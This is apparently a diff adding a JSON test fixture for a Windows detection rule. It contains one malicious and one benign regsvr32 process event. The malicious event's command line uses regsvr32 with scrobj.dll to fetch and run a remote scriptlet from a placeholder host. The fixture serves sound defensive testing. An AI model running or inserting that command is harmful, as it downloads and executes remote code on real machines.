@@ -1,0 +1,41 @@
+{
+  "rule": "SIQ-WIN-EXEC-014",
+  "fire": [
+    {
+      "name": "remote scriptlet",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "regsvr32.exe",
+            "command_line": "regsvr32 /s /n /u /i:http://10.0.0.5/a.sct scrobj.dll",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\regsvr32.exe"
+          }
+        }
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "register a COM DLL",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "regsvr32.exe",
+            "command_line": "regsvr32.exe /s \"C:\\Program Files\\Vendor\\addin.dll\"",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\regsvr32.exe"
+          }
+        }
+      ]
+    }
+  ]
+}
